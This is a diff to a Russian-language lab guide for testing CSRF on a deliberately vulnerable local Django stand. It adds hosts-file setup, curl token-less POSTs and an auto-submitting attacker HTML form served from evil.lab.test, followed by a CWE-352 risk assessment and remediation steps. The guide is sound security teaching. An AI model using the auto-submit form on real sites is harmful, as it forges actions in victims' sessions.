@@ -12,7 +12,7 @@
 **Общая подготовка Kali, запуск уязвимого overlay, synthetic accounts и cookie sessions:** [KALI-QUICKSTART.md](KALI-QUICKSTART.md). Выполните разделы 1–4 перед аутентифицированными проверками; для анонимных LAB cookie jar не требуется.
 
 
-Локальный vulnerable overlay, два отдельных профиля браузера или чистые сессии, тестовый пользователь. Не используйте реальные пользовательские действия или финансовые операции. Убедитесь, что приложение доступно только на loopback.
+Локальный vulnerable overlay и синтетический пользователь `lab_dast_reader`. Для браузерного PoC используйте два локальных sibling-hostname: `app.lab.test` (приложение) и `evil.lab.test` (страница атакующего). Они имеют разные origins, но один schemeful site; поэтому cookie с `SameSite=Lax` отправляется на same-site POST, если Origin-проверка отсутствует. Это демонстрирует реальную CSRF-цепочку в модели скомпрометированного sibling-subdomain, а не произвольного внешнего сайта.
 
 ## 3. Blackbox — разведка изменяющих операций из Kali
 
@@ -101,9 +101,59 @@ ffuf здесь только формирует список кандидато�
 
    Отдельно оцените cross-site достижимость в браузере с учётом SameSite и Origin/Referer. Same-origin POST без токена подтверждает отсутствие токенной проверки на fixture, но не доказывает автоматически, что браузер отправит cookie с чужого сайта.
 
-### 3.3 Подтверждение
+### 3.3 Подтверждение браузерной CSRF-цепочки
 
-Если уязвимый обработчик обнаружен в ходе HTTP discovery или ограниченного локального content discovery, повторить контрольный POST без CSRF и сохранить ответ. Положительное доказательство — сервер принимает изменяющий запрос без токена и состояние синтетического объекта действительно меняется. Затем отдельно проверить cross-site достижимость в локальной тестовой origin-среде и cookie SameSite/Secure.
+CLI-запрос без токена доказывает отсутствие token enforcement, но браузерный PoC должен дополнительно показать, что аутентификационная cookie автоматически отправляется при запросе с другого Origin. Для этого используется same-site sibling-subdomain сценарий: `evil.lab.test` отправляет HTML form на `app.lab.test`. Порты и hostname различаются, значит Origin различается; регистрируемый site остаётся `lab.test`, поэтому браузер отправляет cookie с `SameSite=Lax`.
+
+На Docker-хосте в `.env` добавьте `app.lab.test` в `DJANGO_ALLOWED_HOSTS`, сохранив уже заданные значения. Не меняйте `LAB_BIND_ADDRESS` и не публикуйте порт в WAN. Получите адрес привязки стенда:
+
+```powershell
+$LAB_HOST_IP = (Get-Content .env | Where-Object { $_ -match '^LAB_BIND_ADDRESS=' } | Select-Object -First 1) -replace '^LAB_BIND_ADDRESS=', ''
+if (-not $LAB_HOST_IP) { throw 'LAB_BIND_ADDRESS is missing from .env' }
+Write-Host "LAB_HOST_IP=$LAB_HOST_IP"
+```
+
+Перезапустите overlay после изменения `.env`:
+
+```powershell
+docker compose -f compose.yaml -f compose.vulnerable.yaml up -d --force-recreate web proxy
+docker compose -f compose.yaml -f compose.vulnerable.yaml ps
+```
+
+В Kali создайте локальные имена. Введите значение `LAB_HOST_IP`, напечатанное PowerShell; для Kali на том же компьютере укажите `127.0.0.1`. Для отдельной VM используйте только host-only IPv4:
+
+```bash
+read -rp 'LAB_HOST_IP from the Docker host: ' LAB_HOST_IP
+printf '%s app.lab.test\\n127.0.0.1 evil.lab.test\\n' "$LAB_HOST_IP" | sudo tee -a /etc/hosts
+getent hosts app.lab.test evil.lab.test
+curl -sS -i http://app.lab.test:8001/healthz/
+```
+
+Откройте в браузере Kali `http://app.lab.test:8001/accounts/login/` и войдите как `lab_dast_reader`, используя временный пароль из KALI-QUICKSTART. Убедитесь, что вход завершился успешно. Не используйте cookie jar другого пользователя.
+
+Создайте страницу атакующего с автоматической отправкой только синтетического маркера:
+
+```bash
+cat > lab03-csrf.html <<'HTML'
+<!doctype html>
+<meta charset="utf-8">
+<title>LAB-03 same-site cross-origin CSRF proof</title>
+<form id="csrf" action="http://app.lab.test:8001/_lab/csrf/change-state/" method="POST">
+  <input type="hidden" name="value" value="LAB-CSRF-CROSS-ORIGIN-MARKER">
+</form>
+<script>document.getElementById("csrf").submit();</script>
+HTML
+python3 -m http.server 8002 --bind 127.0.0.1
+```
+
+Не закрывая сервер, откройте в том же браузерном профиле `http://evil.lab.test:8002/lab03-csrf.html`. Браузер должен перейти на ответ приложения с JSON `changed=true` и `LAB-CSRF-CROSS-ORIGIN-MARKER`. В DevTools → Network откройте POST и подтвердите одновременно:
+
+- Request URL — `http://app.lab.test:8001/_lab/csrf/change-state/`;
+- Request Origin — `http://evil.lab.test:8002`, то есть он отличается от Origin приложения;
+- Request Cookie содержит сессионную cookie `lab_dast_reader` (значение не копировать);
+- response — HTTP 200 и `changed=true`.
+
+Это полноценное подтверждение CSRF для same-site sibling-origin threat model при отключённом CSRF middleware. Если cookie не отправлена или ответ перенаправлен на login, не записывайте браузерную эксплуатацию как успешную: проверьте hostname mapping, cookie Domain/SameSite и тот же browser profile. Остановите локальный сервер сочетанием Ctrl+C.
 
 ### Командный сценарий: разведка форм и изменяющих операций
 
@@ -125,9 +175,9 @@ curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|method=|action=|csrfmiddlewar
 В этой лабораторной работе изменяющий fixture endpoint фиксирован: `POST /_lab/csrf/change-state/`. Он не является утверждением, что такой маршрут присутствует в обычном пользовательском интерфейсе.
 
 
-### 3.4 Blackbox-гипотеза и ограничения
+### 3.4 Blackbox-гипотеза и модель браузера
 
-Гипотеза: сервер не требует CSRF-токен для state-changing POST. Положительный same-origin тест подтверждает отсутствие токенной проверки, но не доказывает, что браузер стороннего сайта отправит cookie. SameSite=Lax/Strict, Origin/Referer validation и другие браузерные ограничения могут влиять на эксплуатируемость.
+Гипотеза подтверждается двумя независимыми доказательствами: POST без токена принят из CLI и браузерный POST с другого Origin отправил аутентификационную cookie из same-site sibling-subdomain. `SameSite=Lax` не блокирует same-site cross-origin form submission; отключённый `CsrfViewMiddleware` не отклоняет несовпадающий Origin. Это не следует обобщать на произвольный cross-site домен: там cookie policy может блокировать сессию.
 ### 3.5 Эксплуатация уязвимости в Blackbox
 
 Выполните state-changing POST от имени отдельной тестовой учётной записи без CSRF-токена. Значение marker синтетическое и ограничено сессией LAB.
@@ -139,7 +189,7 @@ grep -F '"changed": true' lab03-exploit.json
 grep -F 'LAB-CSRF-EXPLOIT-MARKER' lab03-exploit.json
 ```
 
-HTTP 200 и изменённое состояние подтверждают отсутствие серверной CSRF-проверки для этого POST. Это доказывает недостаток token enforcement, но само по себе не доказывает, что браузерная cross-site атака проходит SameSite/Origin ограничения. Не используйте чужие сессии и реальные изменяющие операции.
+HTTP 200 и marker подтверждают успешную браузерную CSRF-цепочку из другого Origin при same-site sibling-subdomain модели. Приложите HAR/скриншот Network с замаскированным Cookie value, но сохраните Origin и факт наличия cookie. Не используйте чужие сессии и реальные изменяющие операции.
 
 
 ## 4. Whitebox — первопричина
@@ -210,20 +260,20 @@ curl -sS -i -X POST --data-urlencode 'value=LAB-CSRF-NO-SESSION' http://127.0.0.
 - `curl -sS -i -X POST --data-urlencode 'value=LAB-CSRF-NO-SESSION' http://127.0.0.1:8001/_lab/csrf/change-state/` — Отправляет POST запрос на `http://127.0.0.1:8001/_lab/csrf/change-state/`. `-sS` скрывает progress meter, но показывает сетевые ошибки; `-i` включает HTTP status и response headers в вывод; `-X POST` задаёт метод POST; `--data-urlencode` URL-кодирует передаваемые поля.
 
 
-Первый запрос должен вернуть HTTP 200 и JSON `{"changed":true,"value":"LAB-CSRF-CLI-PROOF"}`, хотя CSRF token не передан. Второй запрос без сессии должен перенаправляться на login. Это доказывает отсутствие CSRF-проверки у fixture handler, но не автоматически доказывает cross-site отправку cookie браузером.
+Первый запрос должен вернуть HTTP 200 и JSON `{"changed":true,"value":"LAB-CSRF-CLI-PROOF"}`, хотя CSRF token не передан. Второй запрос без сессии должен перенаправляться на login. Браузерный PoC выше отдельно подтверждает автоматическую отправку cookie с другого Origin в same-site sibling-subdomain модели.
 
 
 ## 6. Оценка риска
 
 - **CWE-352:** Cross-Site Request Forgery.
-- Подтверждённое: endpoint изменяет тестовое состояние без CSRF-токена.
-- Дополнительно необходимое для межсайтовой эксплуатации: браузер жертвы отправляет аутентификационную cookie и запрос проходит проверки origin.
-- Влияние: изменение состояния с полномочиями пользователя в пределах доступных endpoint.
-- Не заявляйте cross-site exploit, если проверен только same-origin запрос.
+- Подтверждённое при успешном browser PoC: endpoint изменяет состояние без CSRF-токена; запрос с `evil.lab.test` имеет отличный Origin, но браузер отправляет cookie `SameSite=Lax` на `app.lab.test`.
+- Threat model: скомпрометированный или контролируемый атакующим sibling-subdomain в том же site. Это не доказывает отправку cookie с произвольного внешнего site.
+- Влияние: изменение состояния в рамках полномочий аутентифицированного пользователя.
+- В отчёте отдельно фиксируются CLI token-bypass и browser cross-origin same-site PoC.
 
 ## 7. Рекомендации по устранению уязвимости и ретест
 
-Включить CSRF middleware, убрать необоснованный `csrf_exempt`, использовать `{% csrf_token %}` и `X-CSRFToken` для AJAX, сохранять безопасные cookie attributes и origin validation. Повторить запрос без токена — ожидается 403; с корректным токеном — успешный результат. Повторить cross-site browser test и записать фактическое поведение cookie.
+Включить CSRF middleware, убрать необоснованный `csrf_exempt`, использовать `{% csrf_token %}` и `X-CSRFToken` для AJAX, сохранять безопасные cookie attributes и origin validation. Повторить тот же браузерный PoC с `evil.lab.test`: POST без токена должен получить 403, а легитимная форма с токеном — успешный ответ. Одного 404 на защищённом URLconf недостаточно.
 
 ### Командный сценарий: Whitebox и retest защищённого маршрута
 
